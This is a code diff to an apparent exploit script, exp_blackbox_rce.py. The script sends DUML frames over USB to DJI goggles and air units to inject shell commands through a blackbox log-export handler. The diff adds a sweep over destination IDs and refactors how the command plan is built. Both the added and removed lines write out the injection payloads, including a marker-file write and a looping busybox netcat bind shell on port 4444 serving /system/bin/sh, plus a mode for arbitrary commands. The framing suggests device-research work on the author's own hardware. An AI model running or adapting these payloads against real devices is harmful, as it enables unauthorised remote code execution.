@@ -29,6 +29,9 @@ Modes (ALL dry-run by default; --send --yes required to transmit):
                     side effects beyond the df|grep itself)
   --scan            sweep cmd_set 0x19 ids 0x00..0x7f with the "foo"
                     payload to locate the ext handler on OUR firmware
+  --dst-scan        sweep destination ids (default 0x00..0x3f, --dst-from/
+                    --dst-to) with the "foo" payload at 19/31 to locate the
+                    blackbox pack-id on a build whose address is unknown
   --marker          foo;echo ODJI > /blackbox/system/odji_pwned.txt
                     then verify via blackbox listing (00 reply = exec)
   --cmd "C"         arbitrary command; MUST start with "foo;", < 255 B
@@ -46,6 +49,7 @@ Usage:
   exp_blackbox_rce.py --cmd "foo;id > /blackbox/system/odji_id.txt" --send --yes
   exp_blackbox_rce.py --shell --send --yes
   exp_blackbox_rce.py --dst 0x1D --probe --send --yes   # O4 air unit
+  exp_blackbox_rce.py --dst-scan --send --yes            # find the blackbox dst
 """
 import argparse
 import json
@@ -80,6 +84,56 @@ def build_payload(client_string: str) -> bytes:
     if len(b) > 254:
         raise SystemExit("client string too long (>254)")
     return bytes([0x01, 0x02, 0x00, len(b) & 0xFF]) + b + b"\x00"
+
+
+def ctrl_payload(byte0: int, client_string: str = "foo") -> bytes:
+    b = client_string.encode()
+    return bytes([byte0, 0x02, 0x00, len(b) & 0xFF]) + b + b"\x00"
+
+
+def build_commands(args) -> list[tuple[int, int, int, bytes, str]]:
+    """Return the run plan as ``(dst, cmd_set, cmd_id, payload, label)`` tuples.
+
+    Pure function of the parsed arguments so the frame plan can be tested
+    without a USB device: every mode keeps the payload recipe that was proven
+    on the goggles (``01 02 00 <len> <string> 00``) and only the route changes.
+    """
+    cmds: list[tuple[int, int, int, bytes, str]] = []
+    dst = args.dst
+    if args.cancel:
+        cmds.append((dst, CS, CID, ctrl_payload(0x08), "cancel(08)"))
+    if args.stop:
+        cmds.append((dst, CS, CID, ctrl_payload(0x02), "stop(02)"))
+    if args.scan:
+        for cid in range(0x00, 0x80):
+            cmds.append((dst, CS, cid, build_payload("foo"),
+                         f"scan 19/{cid:02x}"))
+        # in case the ext table moved to another cmd_set on this build:
+        # every set at the known id 0x31
+        for cs in range(0x00, 0x100):
+            if cs != CS:
+                cmds.append((dst, cs, 0x31, build_payload("foo"),
+                             f"scan {cs:02x}/31"))
+    if args.dst_scan:
+        for d in range(args.dst_from, args.dst_to + 1):
+            cmds.append((d, CS, CID, build_payload("foo"),
+                         f"dst-scan {d:02x}"))
+    if args.probe:
+        cmds.append((dst, CS, CID, build_payload("foo"), "probe 19/31 'foo'"))
+    if args.marker:
+        cmds.append((dst, CS, CID, build_payload(
+            "foo;echo ODJI > /blackbox/system/odji_pwned.txt"), "marker"))
+    if args.shell:
+        cmds.append((dst, CS, CID, build_payload(
+            "foo;(while true; do /system/xbin/busybox nc -l -p 4444 "
+            "-e /system/bin/sh; done 2>/dev/null &)"), "shell:4444"))
+    if args.cmd:
+        cmds.append((dst, CS, CID, build_payload(args.cmd),
+                     f"cmd {args.cmd!r}"))
+    if args.raw is not None:
+        cmds.append((dst, CS, CID, build_payload(args.raw),
+                     f"raw {args.raw!r}"))
+    return cmds
 
 
 def probe_usb(vid: int = VID_DJI, pid: int | None = None) -> tuple[bool, str]:
@@ -128,6 +182,13 @@ def main():
     ap.add_argument("--stop", action="store_true",
                     help="payload[0]=0x02 (log_export_stop) to clear busy state")
     ap.add_argument("--scan", action="store_true")
+    ap.add_argument("--dst-scan", action="store_true",
+                    help="sweep destination ids with the 19/31 probe payload "
+                         "to locate the blackbox pack-id (default 0x00..0x3f)")
+    ap.add_argument("--dst-from", type=lambda s: int(s, 0), default=0x00,
+                    help="first destination of --dst-scan (default 0x00)")
+    ap.add_argument("--dst-to", type=lambda s: int(s, 0), default=0x3F,
+                    help="last destination of --dst-scan (default 0x3f)")
     ap.add_argument("--marker", action="store_true")
     ap.add_argument("--shell", action="store_true")
     ap.add_argument("--cmd", default=None)
@@ -146,11 +207,13 @@ def main():
                     help="optional directory for blackbox-rce.{txt,jsonl}")
     args = ap.parse_args()
 
-    if not (args.probe or args.scan or args.marker or args.shell or args.cmd
-            or args.cancel or args.stop or args.raw):
-        ap.error("pick a mode: --probe/--scan/--marker/--shell/--cmd/--cancel/--stop/--raw")
-    if (args.marker or args.shell or args.cmd or args.scan or args.cancel
-            or args.stop or args.raw) and not (args.send and args.yes):
+    if not (args.probe or args.scan or args.dst_scan or args.marker
+            or args.shell or args.cmd or args.cancel or args.stop or args.raw):
+        ap.error("pick a mode: --probe/--scan/--dst-scan/--marker/--shell/"
+                 "--cmd/--cancel/--stop/--raw")
+    if (args.marker or args.shell or args.cmd or args.scan or args.dst_scan
+            or args.cancel or args.stop or args.raw) and not (args.send
+                                                             and args.yes):
         ap.error("this mode transmits — require --send --yes (dry-run otherwise)")
     if args.probe and not (args.send and args.yes):
         print("DRY-RUN (add --send --yes to transmit)")
@@ -176,37 +239,8 @@ def main():
         print(report, file=sys.stderr)
         return 1
 
-    src, dst = args.src, args.dst
-
-    def ctrl_payload(byte0: int) -> bytes:
-        return bytes([byte0, 0x02, 0x00, 0x03]) + b"foo" + b"\x00"
-
-    cmds: list[tuple[int, int, bytes, str]] = []
-    if args.cancel:
-        cmds.append((CS, CID, ctrl_payload(0x08), "cancel(08)"))
-    if args.stop:
-        cmds.append((CS, CID, ctrl_payload(0x02), "stop(02)"))
-    if args.scan:
-        for cid in range(0x00, 0x80):
-            cmds.append((CS, cid, build_payload("foo"), f"scan 19/{cid:02x}"))
-        # in case the ext table moved to another cmd_set on this build:
-        # every set at the known id 0x31
-        for cs in range(0x00, 0x100):
-            if cs != CS:
-                cmds.append((cs, 0x31, build_payload("foo"), f"scan {cs:02x}/31"))
-    if args.probe:
-        cmds.append((CS, CID, build_payload("foo"), "probe 19/31 'foo'"))
-    if args.marker:
-        cmds.append((CS, CID, build_payload(
-            "foo;echo ODJI > /blackbox/system/odji_pwned.txt"), "marker"))
-    if args.shell:
-        cmds.append((CS, CID, build_payload(
-            "foo;(while true; do /system/xbin/busybox nc -l -p 4444 "
-            "-e /system/bin/sh; done 2>/dev/null &)"), "shell:4444"))
-    if args.cmd:
-        cmds.append((CS, CID, build_payload(args.cmd), f"cmd {args.cmd!r}"))
-    if args.raw is not None:
-        cmds.append((CS, CID, build_payload(args.raw), f"raw {args.raw!r}"))
+    src = args.src
+    cmds = build_commands(args)
 
     try:
         transport = UsbTransport.find()
@@ -219,9 +253,9 @@ def main():
             transport as t:
         client = DumlClient(t, source=src, seq=0xE000)
         log.write(f"# {time.strftime('%H:%M:%S')} blackbox-rce run: "
-                  f"{[(f'{c:#04x}/{i:#04x}', n) for c, i, _, n in cmds]}\n")
+                  f"{[(f'{d:02x}:{c:#04x}/{i:#04x}', n) for d, c, i, _, n in cmds]}\n")
 
-        def ex(cs, cid, payload, label):
+        def ex(dst, cs, cid, payload, label):
             if not args.send:
                 print(f"DRY  {src:02x}->{dst:02x} {cs:02x}/{cid:02x} "
                       f"payload={payload.hex()}  [{label}]")
@@ -255,9 +289,9 @@ def main():
             print(f"RX   {cs:02x}/{cid:02x} [{label}]: silent")
             return None
 
-        for cs, cid, payload, label in cmds:
+        for dst, cs, cid, payload, label in cmds:
             try:
-                ex(cs, cid, payload, label)
+                ex(dst, cs, cid, payload, label)
             except TransportError as exc:
                 print(f"!! transport error on {cs:02x}/{cid:02x}: {exc}")
                 log.write(f"# transport error: {exc}\n")
